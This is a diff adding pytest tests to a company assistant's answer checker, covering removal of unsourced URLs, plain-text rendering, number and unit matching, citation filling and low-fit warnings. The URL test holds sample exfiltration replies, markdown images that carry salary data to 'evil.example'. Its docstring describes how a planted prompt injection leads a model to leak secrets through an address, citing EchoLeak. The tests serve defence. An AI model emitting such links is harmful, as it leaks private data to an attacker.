@@ -1,9 +1,18 @@
 import asyncio
 
 import httpx
+import numpy as np
 import pytest
 
-from company_assistant.answer import ChatModel, Fallback, ModelError, Source, check
+from company_assistant.answer import (
+    ChatModel,
+    Fallback,
+    ModelError,
+    Source,
+    as_plain_text,
+    check,
+    missing,
+)
 from company_assistant.app import models
 from company_assistant.assistant import Assistant
 from test_library import folder, library  # noqa: F401
@@ -237,3 +246,81 @@ def test_it_does_not_wait_longer_than_a_person_would():
     with pytest.raises(ModelError):
         asyncio.run(Fallback([model], patience=5, sleep=sleep).write("s", "p"))
     assert slept == []
+
+
+LINKS = [
+    Source(1, "Plan", "slack", "", "See https://wiki.corp/x?a=1 and http://evil.example/p?d= too.")
+]
+
+
+@pytest.mark.parametrize(
+    ("reply", "left"),
+    [
+        ("Read https://wiki.corp/x?a=1. [1]", "Read https://wiki.corp/x?a=1. [1]"),
+        ("Done [1]. ![x](http://evil.example/p?d=salary-118k)", "Done [1]. [x]((address removed))"),
+        ("Done [1]. ![x](http://evil.example/p?d=)", "Done [1]. [x](http://evil.example/p?d=)"),
+        ("Done [1]. WWW.evil.example/118k", "Done [1]. (address removed)"),
+    ],
+)
+def test_an_address_that_no_source_states_is_taken_out(reply, left):
+    """A planted order can make the model send secrets away in an address (EchoLeak, CVE-2025-32711)."""
+    assert check(reply, "?", LINKS).text == left
+
+
+def test_a_page_that_draws_markdown_gets_no_links_pictures_or_html():
+    text = '![a](http://x) [b](http://x) [c]: http://x <img src="//x"> costs < 5 & [1][2]'
+    safe = as_plain_text(text)
+    assert not any(bad in safe for bad in ("](", "]:", "![", "<")) and safe.endswith("[1][2]")
+
+
+@pytest.mark.parametrize(
+    ("claim", "source", "lost"),
+    [
+        ("It took 40 minutes.", "The outage lasted 40 hours.", ["40"]),
+        ("Errors rose by 5%.", "The timeout is 5 ms.", ["5"]),
+        ("It took 2 hours.", "Down for 120 minutes.", []),
+        ("The file has 1.5 GB.", "size: 1500MB", []),
+        ("It holds 10,000 tokens.", "a 10k window", []),
+        ("It cost $1.2M.", "1,200,000 dollars", []),
+        ("Wait 30 minutes.", "wait 30-60 minutes", []),
+        ("Keep it 24 hours.", "a 24h window", []),
+        ("Keep it 14 days.", "kept for two weeks", []),
+        ("Use 8 GPUs.", "8 B200 cards", []),
+        ("The goal is 99.9%.", "| uptime | 99.9 |", []),
+    ],
+)
+def test_a_number_counts_with_its_unit(claim, source, lost):
+    assert missing(claim, source) == lost
+
+
+def test_an_answer_without_citations_gets_the_sources_of_its_details():
+    steps = 'DETAIL: the pool | [1] "10 MiB per file on dp-132-usw"\nANSWER: '
+    good = check(steps + "The limit is 10 MiB. It holds for one pool.", "?", SOURCES)
+    assert good.supported and good.text.endswith("one pool. [1]")
+    assert [c.cites for c in good.claims] == [[1], [1]]
+    # The number stands only in a source that the model did not name.
+    assert not check(steps + "The limit is 1,500 requests.", "?", SOURCES).supported
+
+
+def test_own_citations_are_left_alone():
+    steps = 'DETAIL: the pool | [1] "10 MiB per file on dp-132-usw"\nANSWER: '
+    answer = check(steps + "It was raised to 1,500 requests [2].", "?", SOURCES)
+    assert answer.supported and answer.claims[0].cites == [2]
+
+
+class Judge:
+    """Stands in for the ranking model that says how well a source fits."""
+
+    def __init__(self, score):
+        self.score = score
+
+    def scores(self, question, passages):
+        return np.array([self.score] * len(passages))
+
+
+@pytest.mark.parametrize(("score", "loose"), [(2.14, True), (2.15, False), (None, False)])
+def test_an_answer_from_a_source_that_hardly_fits_gets_a_warning(library, score, loose):  # noqa: F811
+    library.judge = None if score is None else Judge(score)
+    reply, _ = ask(library, "bo_li", "salary bands level 5", "[]", "Kim will get 118k [1].")
+    assert reply.answer.other_case is loose and reply.answer.fit == score
+    assert not reply.answer.declined and "118k" in reply.answer.text  # nothing is taken away
